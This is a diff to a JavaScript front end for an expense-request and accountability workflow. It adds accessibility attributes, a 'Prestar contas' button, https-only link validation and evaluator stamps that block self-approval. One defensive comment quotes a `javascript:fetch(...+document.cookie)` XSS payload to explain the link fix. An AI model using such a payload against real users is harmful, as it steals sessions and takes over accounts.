@@ -217,7 +217,7 @@
     const GRUPOS_DIARIA = [{ g: 'A', v: 180 }, { g: 'B', v: 260 }, { g: 'C', v: 310 }, { g: 'D', v: 370 }];
     const COTACAO_USD_PADRAO = 5.20;
 
-    const DOC_ICON = '<i class="fi fi-rr-document cp-doc-row-icon"></i>';
+    const DOC_ICON = '<i class="fi fi-rr-document cp-doc-row-icon" aria-hidden="true"></i>';
 
     /* ---------- Estado ---------- */
     const estado = {
@@ -313,6 +313,25 @@
     /** O que o botao diz, que nao e' a mesma acao nos dois casos. */
     function rotuloReabrir(p) {
         return p && p.status === 'devolvido' ? 'Corrigir' : 'Continuar';
+    }
+
+    /**
+     * Eu tenho prestacao de contas a entregar neste pedido?
+     *
+     * A entrega e' de quem PEDIU — `criadoPor` —, que e' quem a regra do banco
+     * autoriza e quem esta' nesta lista. Tres estados de partida:
+     *
+     *   aprovado          entregar antes do prazo e' virtude, nao erro
+     *   prest_pendente    o prazo dos cinco dias venceu
+     *   prest_pendencia   o Comite recusou documento e pediu outro
+     *
+     * `prest_em_analise` fica de fora: ja' esta' na mao de quem confere, e
+     * reenviar por cima apagaria o que ele esta' avaliando.
+     */
+    function minhaPrestacao(p) {
+        const s = estado.sessao;
+        if (!p || !s || !s.uid || p.criadoPor !== s.uid) return false;
+        return ['aprovado', 'prest_pendente', 'prest_pendencia'].indexOf(p.status) >= 0;
     }
 
     /**
@@ -838,7 +857,7 @@
 
         const lista = ordenar(estado.pedidos.filter(aplicaFiltros));
         if (!lista.length) {
-            host.innerHTML = '<div class="cp-empty"><i class="fi fi-rr-inbox"></i><p>Nenhum pedido encontrado.</p></div>';
+            host.innerHTML = '<div class="cp-empty"><i class="fi fi-rr-inbox" aria-hidden="true"></i><p>Nenhum pedido encontrado.</p></div>';
             if (sumBar) sumBar.textContent = '0 pedidos encontrados';
             return;
         }
@@ -875,6 +894,8 @@
                         <span class="tb-badge ${sc.tb}">${esc(sc.t)}</span>
                         ${meuEEditavel(p) ? `<button type="button" class="cp-continuar"
                             data-continuar="${esc(p.id)}">${esc(rotuloReabrir(p))}</button>` : ''}
+                        ${minhaPrestacao(p) ? `<button type="button" class="cp-continuar"
+                            data-prestar="${esc(p.id)}">Prestar contas</button>` : ''}
                     </div>
                 </div>`;
         }).join('');
@@ -939,12 +960,32 @@
     }
 
     /* ---------- Painel: blocos de documento ---------- */
-    function renderDocRow({ idx, nome, url, status, justificativaRejeicao, showActions, actionClass }) {
+    function renderDocRow({ idx, nome, url, status, justificativaRejeicao, showActions,
+                           actionClass, avaliadoPor }) {
         const key = status || 'pendente';
-        const badge = key === 'aprovado'  ? '<span class="tb-badge tb-ok">Aprovado</span>'
-                    : key === 'rejeitado' ? '<span class="tb-badge tb-danger">Rejeitado</span>'
+        // "Aprovado" e "Aprovado por Fulano" nao dizem a mesma coisa. Sem o
+        // nome, um documento que veio marcado no proprio envio parece decisao
+        // do Comite — e nesta lista o `status` chega pelo mesmo mapa que quem
+        // entrega escreve.
+        const porQuem = avaliadoPor ? ' por ' + esc(avaliadoPor) : '';
+        const badge = key === 'aprovado'  ? '<span class="tb-badge tb-ok">Aprovado' + porQuem + '</span>'
+                    : key === 'rejeitado' ? '<span class="tb-badge tb-danger">Rejeitado' + porQuem + '</span>'
                     : '<span class="tb-badge tb-alerta">Pendente</span>';
-        const link = url
+        // Escapar HTML NAO e' validar URL, e este href e' o botao que o Comite
+        // aperta para conferir.
+        //
+        // `esc()` troca `& < > " '` — e `javascript:fetch('...'+document.cookie)`
+        // nao tem nenhum desses caracteres. Saia intacto no atributo, e
+        // `target="_blank" rel="noopener"` nao protege: o esquema `javascript:`
+        // ignora o target e roda no documento atual, com a sessao de quem
+        // clicou. Quem clica aqui e' o Comite Administrativo — a unica
+        // credencial que aprova pedido e que le a faixa restrita.
+        //
+        // O valor vem do documento do pedido, e agora ha' caminho legitimo para
+        // o AUTOR escrever ali (a entrega da prestacao). O `https://` e' a
+        // trava; o que nao passa cai no mesmo "Não enviado" que ja' existia.
+        const linkOk = /^https:\/\//i.test(String(url || ''));
+        const link = linkOk
             ? `<a class="cp-doc-row-link" href="${esc(url)}" target="_blank" rel="noopener">Visualizar</a>`
             : '<span class="cp-doc-row-link cp-doc-row-link--disabled">Não enviado</span>';
         const motivo = (key === 'rejeitado' && justificativaRejeicao)
@@ -958,12 +999,12 @@
         // ela nao sai, mudar de ideia sobre um anexo e' parte de revisar.
         const acoes = !showActions ? ''
             : (key === 'pendente' ? `
-            <button class="cp-doc-btn cp-doc-btn--aprovar ${actionClass || ''}" data-idx="${idx}" title="Aprovar"><i class="fi fi-rr-check"></i></button>
-            <button class="cp-doc-btn cp-doc-btn--rejeitar ${actionClass || ''}" data-idx="${idx}" title="Rejeitar"><i class="fi fi-rr-cross"></i></button>
+            <button class="cp-doc-btn cp-doc-btn--aprovar ${actionClass || ''}" data-idx="${idx}" title="Aprovar"><i class="fi fi-rr-check" aria-hidden="true"></i></button>
+            <button class="cp-doc-btn cp-doc-btn--rejeitar ${actionClass || ''}" data-idx="${idx}" title="Rejeitar"><i class="fi fi-rr-cross" aria-hidden="true"></i></button>
         ` : `
             <button class="cp-doc-btn cp-doc-btn--desfazer ${actionClass || ''}" data-idx="${idx}"
                 data-desfazer="1" title="Desfazer esta avaliação e voltar a pendente">
-                <i class="fi fi-rr-undo"></i></button>
+                <i class="fi fi-rr-undo" aria-hidden="true"></i></button>
         `);
         return `
             <div class="cp-doc-row cp-doc-row--${esc(key)}" data-idx="${idx}">
@@ -991,13 +1032,13 @@
             ? `<button class="cp-doc-list-aprovar-todos" id="${aprovarTodosBtnId}">Aprovar todos</button>` : '';
         const areaRejeicao = rejectAreaId ? `
             <div class="cp-doc-list-reject-area" id="${rejectAreaId}" hidden>
-                <textarea id="${rejectAreaId}-motivo" placeholder="Justificativa da rejeição do documento..."></textarea>
+                <textarea id="${rejectAreaId}-motivo" aria-label="Justificativa da rejeição do documento" placeholder="Justificativa da rejeição do documento..."></textarea>
                 <button class="cp-doc-list-reject-btn" id="${rejectAreaId}-confirmar">Confirmar rejeição</button>
             </div>` : '';
         return `
             <details class="cp-doc-list cp-doc-list--${variante}"${open ? ' open' : ''}>
                 <summary class="cp-doc-list-summary">
-                    <i class="fi fi-rr-angle-small-down cp-doc-list-chevron"></i>
+                    <i class="fi fi-rr-angle-small-down cp-doc-list-chevron" aria-hidden="true"></i>
                     <span class="cp-doc-list-titulo">${esc(titulo)}</span>
                     <span class="cp-doc-list-counter">${contador}</span>
                     ${btnTodos}
@@ -1091,7 +1132,7 @@
              +  linha('Este pedido', -s.este)
              +  linha('Sobra depois deste', s.sobra, s.sobra < 0 ? 'cp-saldo-estouro' : 'cp-saldo-ok');
         if (s.sobra < 0) {
-            html += '<div class="cp-regra-alerta"><i class="fi fi-rr-triangle-warning"></i>'
+            html += '<div class="cp-regra-alerta"><i class="fi fi-rr-triangle-warning" aria-hidden="true"></i>'
                 + '<span>Aprovar este pedido estoura a rubrica em <strong>'
                 + esc(fmtMoeda(-s.sobra)) + '</strong>. O teto é anual e o remanejamento '
                 + 'entre exercícios é vedado.</span></div>';
@@ -1139,7 +1180,7 @@
                           + ' neste pedido = ' + (diasTotais + diasEste) + '</span>' : '')
             + '</div></div>';
 
-        html += '<p class="cp-hist-ressalva"><i class="fi fi-rr-info"></i>'
+        html += '<p class="cp-hist-ressalva"><i class="fi fi-rr-info" aria-hidden="true"></i>'
             + '<span>Esta soma conta <strong>apenas o que passou por este sistema</strong>. '
             + 'Missão aprovada fora dele, ou antes de a Rede começar a usá-lo, não aparece '
             + 'aqui — confirme com a instituição antes de usar este número para aplicar '
@@ -1182,7 +1223,7 @@
                  +  p_('Valor:', it.valor)
                  +  p_('Prazo:', it.prazo);
             if (it.alerta) {
-                html += '<div class="cp-regra-alerta"><i class="fi fi-rr-triangle-warning"></i>'
+                html += '<div class="cp-regra-alerta"><i class="fi fi-rr-triangle-warning" aria-hidden="true"></i>'
                      + '<span>' + esc(it.alerta) + '</span></div>';
             }
             // O que o edital manda anexar PARA ESTE ITEM, conferido contra o
@@ -1196,7 +1237,7 @@
                     + exigidos.map(d => {
                         const veio = anexados.some(a => a.includes(norm(d).slice(0, 24)));
                         return '<li class="' + (veio ? 'cp-regra-doc-ok' : 'cp-regra-doc-falta') + '">'
-                            + '<i class="fi fi-rr-' + (veio ? 'check' : 'cross-small') + '"></i>'
+                            + '<i class="fi fi-rr-' + (veio ? 'check' : 'cross-small') + '" aria-hidden="true"></i>'
                             + '<span>' + esc(d) + '</span></li>';
                     }).join('')
                     + '</ul><span class="cp-regra-nota">A conferência é pelo rótulo do anexo — '
@@ -1206,7 +1247,7 @@
 
         if (vedados.length) {
             html += '<details class="cp-vedados"><summary>'
-                + '<i class="fi fi-rr-ban"></i> O que esta rubrica <strong>não paga</strong>'
+                + '<i class="fi fi-rr-ban" aria-hidden="true"></i> O que esta rubrica <strong>não paga</strong>'
                 + '<span class="cp-vedados-n">' + vedados.length + '</span></summary><ul>'
                 + vedados.map(v => '<li><strong>' + esc(v.item) + '</strong>'
                     + (v.porque ? '<span>' + esc(v.porque) + '</span>' : '') + '</li>').join('')
@@ -1585,7 +1626,15 @@
                 url: d && d.url,
                 status: d && d.status,
                 justificativaRejeicao: d && d.justificativaRejeicao,
-                showActions: revisar && !!(d && d.url) && ((d && d.status) || 'pendente') === 'pendente',
+                // Sem o filtro por status, de proposito: um documento que
+                // chegou marcado `aprovado` pelo proprio autor ficaria SEM
+                // botao nenhum — nem o de desfazer —, e o Comite nao teria
+                // como recusa-lo. E' a mesma decisao que a lista de anexos do
+                // pedido ja' tomava (`showActions: revisar`, mais acima).
+                showActions: revisar && !!(d && d.url),
+                // Quem carimbou, para a linha nao parecer decisao de quem
+                // entregou.
+                avaliadoPor: d && d.avaliado_nome,
                 actionClass: 'cp-prest-action',
             }));
             html += renderDocList({
@@ -1602,7 +1651,7 @@
         }
 
         if (p.status === 'enviado' && PODE_APROVAR) {
-            html += '<textarea class="cp-motivo-input" id="motivo-rejeicao" placeholder="Descreva o motivo da devolução..." style="margin-top:12px;"></textarea>';
+            html += '<textarea class="cp-motivo-input" id="motivo-rejeicao" aria-label="Motivo da devolução do pedido" placeholder="Descreva o motivo da devolução..." style="margin-top:12px;"></textarea>';
             html += '<button id="confirmar-rejeicao-pedido" class="cp-doc-list-reject-btn" style="display:none;margin-top:6px;">Confirmar devolução</button>';
         }
 
@@ -1693,15 +1742,19 @@
                     </span>
                     ${p.status === 'enviado' && PODE_APROVAR ? `
                         <button type="button" class="mb-btn cp-btn-devolver" id="btn-rejeitar">
-                            <i class="fi fi-rr-arrow-left"></i> Devolver</button>
+                            <i class="fi fi-rr-arrow-left" aria-hidden="true"></i> Devolver</button>
                         <button type="button" class="mb-btn mb-btn-primario" id="btn-aprovar">
-                            <i class="fi fi-rr-check"></i> Aprovar</button>
+                            <i class="fi fi-rr-check" aria-hidden="true"></i> Aprovar</button>
                     ` : ''}
                     ${meuEEditavel(p) ? `
                         <button type="button" class="mb-btn mb-btn-primario" id="btn-corrigir">
-                            <i class="fi fi-rr-edit"></i> ${esc(rotuloReabrir(p))}</button>
+                            <i class="fi fi-rr-edit" aria-hidden="true"></i> ${esc(rotuloReabrir(p))}</button>
                     ` : ''}
-                    <button class="cp-painel-close" id="painel-close"><i class="fi fi-rr-cross"></i></button>
+                    ${minhaPrestacao(p) ? `
+                        <button type="button" class="mb-btn mb-btn-primario" id="btn-prestar">
+                            <i class="fi fi-rr-receipt" aria-hidden="true"></i> Prestar contas</button>
+                    ` : ''}
+                    <button class="cp-painel-close" id="painel-close" aria-label="Fechar o painel"><i class="fi fi-rr-cross" aria-hidden="true"></i></button>
                 </div>
             </div>`;
 
@@ -1725,6 +1778,9 @@
         // botao na linha da lista — com o motivo ja' fora da vista.
         const corrigir = document.getElementById('btn-corrigir');
         if (corrigir) corrigir.addEventListener('click', () => reabrirParaAutor(p.id));
+
+        const prestar = document.getElementById('btn-prestar');
+        if (prestar) prestar.addEventListener('click', () => prestarContas(p.id));
 
         if (p.status === 'enviado' && PODE_APROVAR) {
             const btnAprovar = document.getElementById('btn-aprovar');
@@ -1896,10 +1952,29 @@
         if (!p) return;
         const docs = arr(p.prestacao && p.prestacao.documentos).map(d => Object.assign({}, d));
         if (!docs[idx]) return;
+        const quem = autorDaAcao();
         docs[idx].status = status;
         if (justificativa) docs[idx].justificativaRejeicao = justificativa;
+        // O CARIMBO de quem avaliou — e' ele que distingue decisao de string.
+        //
+        // O `status` de cada documento chega no mesmo mapa `prestacao` que o
+        // AUTOR grava ao entregar, e a regra do Firestore nao consegue olhar
+        // dentro de um array: `affectedKeys()` e' de primeiro nivel. Sem
+        // carimbo, um autor que gravasse os proprios documentos como
+        // `aprovado` fechava a prestacao — o Comite via linhas verdes, e
+        // `todosAprovados` contava o carimbo de quem entregou.
+        if (status === 'pendente') {
+            delete docs[idx].avaliado_por;
+            delete docs[idx].avaliado_em;
+        } else {
+            docs[idx].avaliado_por = quem.uid;
+            docs[idx].avaliado_nome = quem.nome;
+            docs[idx].avaliado_em = new Date().toISOString();
+        }
 
-        const todosAprovados = docs.every(d => d.status === 'aprovado');
+        // `avaliado_por`, e nao `status === 'aprovado'`: so' fecha a prestacao
+        // o que ALGUEM do Comite carimbou.
+        const todosAprovados = docs.every(d => d.status === 'aprovado' && !!d.avaliado_por);
         const temRejeitado = docs.some(d => d.status === 'rejeitado');
         let novoStatus, novoPrest;
         if (todosAprovados)      { novoStatus = 'prest_aprovada';  novoPrest = 'aprovado'; }
@@ -1907,7 +1982,7 @@
         else                     { novoStatus = 'prest_em_analise'; novoPrest = 'em_analise'; }
 
         const historico = arr(p.historico).slice();
-        const a = autorDaAcao();
+        const a = quem;
         const entrada = { acao: `doc_${status}`, doc: docs[idx].nome || '',
                           por: a.uid, por_nome: a.nome, em: new Date().toISOString() };
         if (justificativa) entrada.justificativa = justificativa;
@@ -2036,6 +2111,21 @@
      * segundo revelava o formulario, com o foco ja' perdido num campo que ela
      * nao enxergava.
      */
+    /** Mesma tela, mesmo modal — o pedido recolhido e os comprovantes abertos. */
+    function prestarContas(id) {
+        const p = estado.pedidos.find(x => x && x.id === id);
+        if (!p || !minhaPrestacao(p) || !window.CGT_PEDIDO) return;
+        fecharPainel();
+        window.CGT_PEDIDO.abrir({
+            sessao: estado.sessao,
+            rede: estado.rede,
+            projeto_nome: nomeDoProjeto(),
+            pedido: p,
+            modo: 'prestacao',
+            aoGravar: recarregar,
+        });
+    }
+
     function reabrirParaAutor(id) {
         const p = estado.pedidos.find(x => x && x.id === id);
         if (!p || !meuEEditavel(p) || !window.CGT_PEDIDO) return;
@@ -2061,6 +2151,12 @@
                 if (cont) {
                     e.stopPropagation();
                     reabrirParaAutor(cont.dataset.continuar);
+                    return;
+                }
+                const prest = e.target.closest('[data-prestar]');
+                if (prest) {
+                    e.stopPropagation();
+                    prestarContas(prest.dataset.prestar);
                     return;
                 }
                 const card = e.target.closest('.cp-pedido');
@@ -2142,7 +2238,7 @@
         el.className = 'cgt-aviso';
         // "a rede inteira", e nao "o seu escopo": o unico papel que le esta
         // faixa e' o Comite Gestor, e o escopo dele e' a rede toda.
-        el.innerHTML = '<i class="fi fi-rr-info"></i> <span>Você acompanha aqui os pedidos '
+        el.innerHTML = '<i class="fi fi-rr-info" aria-hidden="true"></i> <span>Você acompanha aqui os pedidos '
             + 'da rede inteira, e abre os do envelope institucional. '
             + 'Aprovar e devolver é do Comitê Administrativo.</span>';
         main.insertBefore(el, main.firstChild);
@@ -2240,7 +2336,7 @@
         // No telefone o rotulo sai e fica so' o icone: o nome da acao tem de
         // continuar dito em algum lugar.
         btn.setAttribute('aria-label', 'Fazer pedido');
-        btn.innerHTML = '<i class="fi fi-rr-plus-small"></i>'
+        btn.innerHTML = '<i class="fi fi-rr-plus-small" aria-hidden="true"></i>'
             + '<span class="cp-btn-pedir-txt">Fazer pedido</span>';
         // Antes do avatar, que é o canto da conta, não da tela. Sem o topbar
         // — servidor local sem `nav.js` — o botão cai na linha de filtros, que
